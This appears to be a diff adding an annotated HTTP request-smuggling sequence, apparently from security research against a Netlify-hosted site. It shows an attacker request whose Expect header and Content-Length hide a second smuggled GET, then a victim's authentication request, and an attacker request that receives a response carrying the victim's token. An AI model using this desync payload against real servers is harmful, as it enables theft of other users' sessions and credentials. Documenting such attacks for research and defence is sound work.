@@ -1,0 +1,17 @@
+{[!!!attacker!!!]POST /images/ HTTP/1.1
+Host: <redacted-netlify>
+Expect: 100-continue[!!!visible - but ignored b/c body already recvd!!!]
+Content-Length: 57[!!!visible!!!]
+
+GET /letter-picker HTTP/1.1
+Host: <redacted-netlify>
+
+}[!!!recv response 1 here!!!]{[!!!victim!!!]POST /authenticate HTTP/1.1
+Host: ???
+????: ??????
+
+}[!!!recv response 2 here!!!]{[!!!attacker!!!]GET / HTTP/1.1
+Host: <redacted-netlify>
+????: ??????
+
+}[!!!recv response 3 with token here!!!][!!!recv response 4 here!!!]{
